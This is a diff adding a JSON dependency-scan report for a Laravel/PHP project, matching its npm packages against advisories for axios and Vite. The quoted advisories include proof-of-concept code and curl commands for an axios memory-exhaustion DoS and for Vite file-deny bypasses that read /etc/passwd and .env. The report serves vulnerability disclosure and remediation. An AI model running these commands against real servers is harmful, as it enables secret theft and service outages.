@@ -1,0 +1,1407 @@
+{
+  "scan_metadata": {
+    "target_directory": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2",
+    "total_dependencies": 16,
+    "vulnerable_dependencies": 7,
+    "scan_timestamp": "2025-11-30 13:34:25"
+  },
+  "dependencies": [
+    {
+      "name": "@tailwindcss/vite",
+      "version": "^4.0.0",
+      "package_manager": "npm",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "axios",
+      "version": "^1.8.2",
+      "package_manager": "npm",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "concurrently",
+      "version": "^9.0.1",
+      "package_manager": "npm",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "laravel-vite-plugin",
+      "version": "^1.2.0",
+      "package_manager": "npm",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "tailwindcss",
+      "version": "^4.0.0",
+      "package_manager": "npm",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "vite",
+      "version": "^6.2.4",
+      "package_manager": "npm",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "php",
+      "version": "^8.2",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": false
+    },
+    {
+      "name": "laravel/framework",
+      "version": "^12.0",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": false
+    },
+    {
+      "name": "laravel/tinker",
+      "version": "^2.10.1",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": false
+    },
+    {
+      "name": "fakerphp/faker",
+      "version": "^1.23",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "laravel/pail",
+      "version": "^1.2.2",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "laravel/pint",
+      "version": "^1.13",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "laravel/sail",
+      "version": "^1.41",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "mockery/mockery",
+      "version": "^1.6",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "nunomaduro/collision",
+      "version": "^8.6",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    },
+    {
+      "name": "phpunit/phpunit",
+      "version": "^11.5.3",
+      "package_manager": "composer",
+      "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/composer.json",
+      "line_number": 0,
+      "is_direct": true,
+      "is_dev_dependency": true
+    }
+  ],
+  "vulnerability_matches": [
+    {
+      "dependency": {
+        "name": "axios",
+        "version": "^1.8.2",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-4hjh-wcwx-xvwj",
+        "summary": "Axios is vulnerable to DoS attack through lack of data size check",
+        "details": "## Summary\n\nWhen Axios runs on Node.js and is given a URL with the `data:` scheme, it does not perform HTTP. Instead, its Node http adapter decodes the entire payload into memory (`Buffer`/`Blob`) and returns a synthetic 200 response.\nThis path ignores `maxContentLength` / `maxBodyLength` (which only protect HTTP responses), so an attacker can supply a very large `data:` URI and cause the process to allocate unbounded memory and crash (DoS), even if the caller requested `responseType: 'stream'`.\n\n## Details\n\nThe Node adapter (`lib/adapters/http.js`) supports the `data:` scheme. When `axios` encounters a request whose URL starts with `data:`, it does not perform an HTTP request. Instead, it calls `fromDataURI()` to decode the Base64 payload into a Buffer or Blob.\n\nRelevant code from [`[httpAdapter](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L231)`](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L231):\n\n```js\nconst fullPath = buildFullPath(config.baseURL, config.url, config.allowAbsoluteUrls);\nconst parsed = new URL(fullPath, platform.hasBrowserEnv ? platform.origin : undefined);\nconst protocol = parsed.protocol || supportedProtocols[0];\n\nif (protocol === 'data:') {\n  let convertedData;\n  if (method !== 'GET') {\n    return settle(resolve, reject, { status: 405, ... });\n  }\n  convertedData = fromDataURI(config.url, responseType === 'blob', {\n    Blob: config.env && config.env.Blob\n  });\n  return settle(resolve, reject, { data: convertedData, status: 200, ... });\n}\n```\n\nThe decoder is in [`[lib/helpers/fromDataURI.js](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/helpers/fromDataURI.js#L27)`](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/helpers/fromDataURI.js#L27):\n\n```js\nexport default function fromDataURI(uri, asBlob, options) {\n  ...\n  if (protocol === 'data') {\n    uri = protocol.length ? uri.slice(protocol.length + 1) : uri;\n    const match = DATA_URL_PATTERN.exec(uri);\n    ...\n    const body = match[3];\n    const buffer = Buffer.from(decodeURIComponent(body), isBase64 ? 'base64' : 'utf8');\n    if (asBlob) { return new _Blob([buffer], {type: mime}); }\n    return buffer;\n  }\n  throw new AxiosError('Unsupported protocol ' + protocol, ...);\n}\n```\n\n* The function decodes the entire Base64 payload into a Buffer with no size limits or sanity checks.\n* It does **not** honour `config.maxContentLength` or `config.maxBodyLength`, which only apply to HTTP streams.\n* As a result, a `data:` URI of arbitrary size can cause the Node process to allocate the entire content into memory.\n\nIn comparison, normal HTTP responses are monitored for size, the HTTP adapter accumulates the response into a buffer and will reject when `totalResponseBytes` exceeds [`[maxContentLength](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L550)`](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L550). No such check occurs for `data:` URIs.\n\n\n## PoC\n\n```js\nconst axios = require('axios');\n\nasync function main() {\n  // this example decodes ~120 MB\n  const base64Size = 160_000_000; // 120 MB after decoding\n  const base64 = 'A'.repeat(base64Size);\n  const uri = 'data:application/octet-stream;base64,' + base64;\n\n  console.log('Generating URI with base64 length:', base64.length);\n  const response = await axios.get(uri, {\n    responseType: 'arraybuffer'\n  });\n\n  console.log('Received bytes:', response.data.length);\n}\n\nmain().catch(err => {\n  console.error('Error:', err.message);\n});\n```\n\nRun with limited heap to force a crash:\n\n```bash\nnode --max-old-space-size=100 poc.js\n```\n\nSince Node heap is capped at 100 MB, the process terminates with an out-of-memory error:\n\n```\n<--- Last few GCs --->\n\u2026\nFATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory\n1: 0x\u2026 node::Abort() \u2026\n\u2026\n```\n\nMini Real App PoC:\nA small link-preview service that uses axios streaming, keep-alive agents, timeouts, and a JSON body. It allows data: URLs which axios fully ignore `maxContentLength `, `maxBodyLength` and decodes into memory on Node before streaming enabling DoS.\n\n```js\nimport express from \"express\";\nimport morgan from \"morgan\";\nimport axios from \"axios\";\nimport http from \"node:http\";\nimport https from \"node:https\";\nimport { PassThrough } from \"node:stream\";\n\nconst keepAlive = true;\nconst httpAgent = new http.Agent({ keepAlive, maxSockets: 100 });\nconst httpsAgent = new https.Agent({ keepAlive, maxSockets: 100 });\nconst axiosClient = axios.create({\n  timeout: 10000,\n  maxRedirects: 5,\n  httpAgent, httpsAgent,\n  headers: { \"User-Agent\": \"axios-poc-link-preview/0.1 (+node)\" },\n  validateStatus: c => c >= 200 && c < 400\n});\n\nconst app = express();\nconst PORT = Number(process.env.PORT || 8081);\nconst BODY_LIMIT = process.env.MAX_CLIENT_BODY || \"50mb\";\n\napp.use(express.json({ limit: BODY_LIMIT }));\napp.use(morgan(\"combined\"));\n\napp.get(\"/healthz\", (req,res)=>res.send(\"ok\"));\n\n/**\n * POST /preview { \"url\": \"<http|https|data URL>\" }\n * Uses axios streaming but if url is data:, axios fully decodes into memory first (DoS vector).\n */\n\napp.post(\"/preview\", async (req, res) => {\n  const url = req.body?.url;\n  if (!url) return res.status(400).json({ error: \"missing url\" });\n\n  let u;\n  try { u = new URL(String(url)); } catch { return res.status(400).json({ error: \"invalid url\" }); }\n\n  // Developer allows using data:// in the allowlist\n  const allowed = new Set([\"http:\", \"https:\", \"data:\"]);\n  if (!allowed.has(u.protocol)) return res.status(400).json({ error: \"unsupported scheme\" });\n\n  const controller = new AbortController();\n  const onClose = () => controller.abort();\n  res.on(\"close\", onClose);\n\n  const before = process.memoryUsage().heapUsed;\n\n  try {\n    const r = await axiosClient.get(u.toString(), {\n      responseType: \"stream\",\n      maxContentLength: 8 * 1024, // Axios will ignore this for data:\n      maxBodyLength: 8 * 1024,    // Axios will ignore this for data:\n      signal: controller.signal\n    });\n\n    // stream only the first 64KB back\n    const cap = 64 * 1024;\n    let sent = 0;\n    const limiter = new PassThrough();\n    r.data.on(\"data\", (chunk) => {\n      if (sent + chunk.length > cap) { limiter.end(); r.data.destroy(); }\n      else { sent += chunk.length; limiter.write(chunk); }\n    });\n    r.data.on(\"end\", () => limiter.end());\n    r.data.on(\"error\", (e) => limiter.destroy(e));\n\n    const after = process.memoryUsage().heapUsed;\n    res.set(\"x-heap-increase-mb\", ((after - before)/1024/1024).toFixed(2));\n    limiter.pipe(res);\n  } catch (err) {\n    const after = process.memoryUsage().heapUsed;\n    res.set(\"x-heap-increase-mb\", ((after - before)/1024/1024).toFixed(2));\n    res.status(502).json({ error: String(err?.message || err) });\n  } finally {\n    res.off(\"close\", onClose);\n  }\n});\n\napp.listen(PORT, () => {\n  console.log(`axios-poc-link-preview listening on http://0.0.0.0:${PORT}`);\n  console.log(`Heap cap via NODE_OPTIONS, JSON limit via MAX_CLIENT_BODY (default ${BODY_LIMIT}).`);\n});\n```\nRun this app and send 3 post requests:\n```sh\nSIZE_MB=35 node -e 'const n=+process.env.SIZE_MB*1024*1024; const b=Buffer.alloc(n,65).toString(\"base64\"); process.stdout.write(JSON.stringify({url:\"data:application/octet-stream;base64,\"+b}))' \\\n| tee payload.json >/dev/null\nseq 1 3 | xargs -P3 -I{} curl -sS -X POST \"$URL\" -H 'Content-Type: application/json' --data-binary @payload.json -o /dev/null```\n```\n\n---\n\n## Suggestions\n\n1. **Enforce size limits**\n   For `protocol === 'data:'`, inspect the length of the Base64 payload before decoding. If `config.maxContentLength` or `config.maxBodyLength` is set, reject URIs whose payload exceeds the limit.\n\n2. **Stream decoding**\n   Instead of decoding the entire payload in one `Buffer.from` call, decode the Base64 string in chunks using a streaming Base64 decoder. This would allow the application to process the data incrementally and abort if it grows too large.",
+        "severity": [
+          {
+            "type": "CVSS_V3",
+            "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "axios",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/axios"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "1.0.0"
+                  },
+                  {
+                    "fixed": "1.12.0"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-4hjh-wcwx-xvwj/GHSA-4hjh-wcwx-xvwj.json"
+            }
+          },
+          {
+            "package": {
+              "name": "axios",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/axios"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "0"
+                  },
+                  {
+                    "fixed": "0.30.2"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-4hjh-wcwx-xvwj/GHSA-4hjh-wcwx-xvwj.json"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/security/advisories/GHSA-4hjh-wcwx-xvwj"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-58754"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/pull/7011"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/pull/7034"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/commit/945435fc51467303768202250debb8d4ae892593"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/commit/a1b1d3f073a988601583a604f5f9f5d05a3d0b67"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/axios/axios"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/releases/tag/v0.30.2"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/axios/axios/releases/tag/v1.12.0"
+          }
+        ],
+        "published": "2025-09-11T21:07:55Z",
+        "modified": "2025-09-29T19:03:57Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-58754"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-09-11T21:07:55Z",
+          "cwe_ids": [
+            "CWE-770"
+          ],
+          "severity": "HIGH",
+          "github_reviewed": true,
+          "nvd_published_at": "2025-09-12T02:15:46Z"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=1.0.0<1.12.0, >=0<0.30.2",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    },
+    {
+      "dependency": {
+        "name": "vite",
+        "version": "^6.2.4",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-356w-63v5-8wf4",
+        "summary": "Vite has an `server.fs.deny` bypass with an invalid `request-target`",
+        "details": "### Summary\nThe contents of arbitrary files can be returned to the browser if the dev server is running on Node or Bun.\n\n### Impact\nOnly apps with the following conditions are affected.\n\n- explicitly exposing the Vite dev server to the network (using --host or [server.host config option](https://vitejs.dev/config/server-options.html#server-host))\n- running the Vite dev server on runtimes that are not Deno (e.g. Node, Bun)\n\n### Details\n\n[HTTP 1.1 spec (RFC 9112) does not allow `#` in `request-target`](https://datatracker.ietf.org/doc/html/rfc9112#section-3.2). Although an attacker can send such a request. For those requests with an invalid `request-line` (it includes `request-target`), the spec [recommends to reject them with 400 or 301](https://datatracker.ietf.org/doc/html/rfc9112#section-3.2-4). The same can be said for HTTP 2 ([ref1](https://datatracker.ietf.org/doc/html/rfc9113#section-8.3.1-2.4.1), [ref2](https://datatracker.ietf.org/doc/html/rfc9113#section-8.3.1-3), [ref3](https://datatracker.ietf.org/doc/html/rfc9113#section-8.1.1-3)).\n\nOn Node and Bun, those requests are not rejected internally and is passed to the user land. For those requests, the value of [`http.IncomingMessage.url`](https://nodejs.org/docs/latest-v22.x/api/http.html#messageurl) contains `#`. Vite assumed `req.url` won't contain `#` when checking `server.fs.deny`, allowing those kinds of requests to bypass the check.\n\nOn Deno, those requests are not rejected internally and is passed to the user land as well. But for those requests, the value of `http.IncomingMessage.url` did not contain `#`. \n\n### PoC\n```\nnpm create vite@latest\ncd vite-project/\nnpm install\nnpm run dev\n```\nsend request to read `/etc/passwd`\n```\ncurl --request-target /@fs/Users/doggy/Desktop/vite-project/#/../../../../../etc/passwd http://127.0.0.1:5173\n```",
+        "severity": [
+          {
+            "type": "CVSS_V4",
+            "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.2.0"
+                  },
+                  {
+                    "fixed": "6.2.6"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-356w-63v5-8wf4/GHSA-356w-63v5-8wf4.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.1.0"
+                  },
+                  {
+                    "fixed": "6.1.5"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-356w-63v5-8wf4/GHSA-356w-63v5-8wf4.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.0.0"
+                  },
+                  {
+                    "fixed": "6.0.15"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-356w-63v5-8wf4/GHSA-356w-63v5-8wf4.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "5.0.0"
+                  },
+                  {
+                    "fixed": "5.4.18"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-356w-63v5-8wf4/GHSA-356w-63v5-8wf4.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "0"
+                  },
+                  {
+                    "fixed": "4.5.13"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-356w-63v5-8wf4/GHSA-356w-63v5-8wf4.json"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/security/advisories/GHSA-356w-63v5-8wf4"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-32395"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/175a83909f02d3b554452a7bd02b9f340cdfef70"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/vitejs/vite"
+          }
+        ],
+        "published": "2025-04-11T14:06:03Z",
+        "modified": "2025-04-11T14:06:03Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-32395"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-04-11T14:06:03Z",
+          "github_reviewed": true,
+          "cwe_ids": [
+            "CWE-200"
+          ],
+          "nvd_published_at": "2025-04-10T14:15:29Z",
+          "severity": "MODERATE"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=6.2.0<6.2.6, >=6.1.0<6.1.5, >=6.0.0<6.0.15, >=5.0.0<5.4.18, >=0<4.5.13",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    },
+    {
+      "dependency": {
+        "name": "vite",
+        "version": "^6.2.4",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-859w-5945-r5v3",
+        "summary": "Vite's server.fs.deny bypassed with /. for files under project root",
+        "details": "### Summary\nThe contents of files in [the project `root`](https://vite.dev/config/shared-options.html#root) that are denied by a file matching pattern can be returned to the browser.\n\n### Impact\n\nOnly apps explicitly exposing the Vite dev server to the network (using --host or [server.host config option](https://vitejs.dev/config/server-options.html#server-host)) are affected.\nOnly files that are under [project `root`](https://vite.dev/config/shared-options.html#root) and are denied by a file matching pattern can be bypassed.\n\n- Examples of file matching patterns: `.env`, `.env.*`, `*.{crt,pem}`, `**/.env`\n- Examples of other patterns: `**/.git/**`, `.git/**`, `.git/**/*`\n\n### Details\n[`server.fs.deny`](https://vite.dev/config/server-options.html#server-fs-deny) can contain patterns matching against files (by default it includes `.env`, `.env.*`, `*.{crt,pem}` as such patterns).\nThese patterns were able to bypass for files under `root` by using a combination of slash and dot (`/.`).\n\n### PoC\n```\nnpm create vite@latest\ncd vite-project/\ncat \"secret\" > .env\nnpm install\nnpm run dev\ncurl --request-target /.env/. http://localhost:5173\n```\n\n![image](https://github.com/user-attachments/assets/822f4416-aa42-461f-8c95-a88d155e674b)\n![image](https://github.com/user-attachments/assets/42902144-863a-4afb-ac5b-fc16effa37cc)",
+        "severity": [
+          {
+            "type": "CVSS_V4",
+            "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.3.0"
+                  },
+                  {
+                    "fixed": "6.3.4"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-859w-5945-r5v3/GHSA-859w-5945-r5v3.json",
+              "last_known_affected_version_range": "<= 6.3.3"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.2.0"
+                  },
+                  {
+                    "fixed": "6.2.7"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-859w-5945-r5v3/GHSA-859w-5945-r5v3.json",
+              "last_known_affected_version_range": "<= 6.2.6"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.0.0"
+                  },
+                  {
+                    "fixed": "6.1.6"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-859w-5945-r5v3/GHSA-859w-5945-r5v3.json",
+              "last_known_affected_version_range": "<= 6.1.5"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "5.0.0"
+                  },
+                  {
+                    "fixed": "5.4.19"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-859w-5945-r5v3/GHSA-859w-5945-r5v3.json",
+              "last_known_affected_version_range": "<= 5.4.18"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "0"
+                  },
+                  {
+                    "fixed": "4.5.14"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-859w-5945-r5v3/GHSA-859w-5945-r5v3.json",
+              "last_known_affected_version_range": "<= 4.5.13"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/security/advisories/GHSA-859w-5945-r5v3"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-46565"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/c22c43de612eebb6c182dd67850c24e4fab8cacb"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/vitejs/vite"
+          }
+        ],
+        "published": "2025-04-30T17:40:27Z",
+        "modified": "2025-05-02T15:33:47Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-46565"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-04-30T17:40:27Z",
+          "github_reviewed": true,
+          "cwe_ids": [
+            "CWE-22"
+          ],
+          "nvd_published_at": "2025-05-01T18:15:57Z",
+          "severity": "MODERATE"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=6.3.0<6.3.4, >=6.2.0<6.2.7, >=6.0.0<6.1.6, >=5.0.0<5.4.19, >=0<4.5.14",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    },
+    {
+      "dependency": {
+        "name": "vite",
+        "version": "^6.2.4",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-93m4-6634-74q7",
+        "summary": "vite allows server.fs.deny bypass via backslash on Windows",
+        "details": "### Summary\nFiles denied by [`server.fs.deny`](https://vitejs.dev/config/server-options.html#server-fs-deny) were sent if the URL ended with `\\` when the dev server is running on Windows.\n\n### Impact\nOnly apps that match the following conditions are affected:\n\n- explicitly exposes the Vite dev server to the network (using --host or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n- running the dev server on Windows\n\n### Details\n`server.fs.deny` can contain patterns matching against files (by default it includes `.env`, `.env.*`, `*.{crt,pem}` as such patterns). These patterns were able to bypass by using a back slash(`\\`). The root cause is that `fs.readFile('/foo.png/')` loads `/foo.png`.\n\n### PoC\n```shell\nnpm create vite@latest\ncd vite-project/\ncat \"secret\" > .env\nnpm install\nnpm run dev\ncurl --request-target /.env\\ http://localhost:5173\n```\n<img width=\"1593\" height=\"616\" alt=\"image\" src=\"https://github.com/user-attachments/assets/36212f4e-1d3c-4686-b16f-16b35ca9e175\" />",
+        "severity": [
+          {
+            "type": "CVSS_V4",
+            "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "7.1.0"
+                  },
+                  {
+                    "fixed": "7.1.11"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "<= 7.1.10"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "7.0.0"
+                  },
+                  {
+                    "fixed": "7.0.8"
+                  }
+                ]
+              }
+            ],
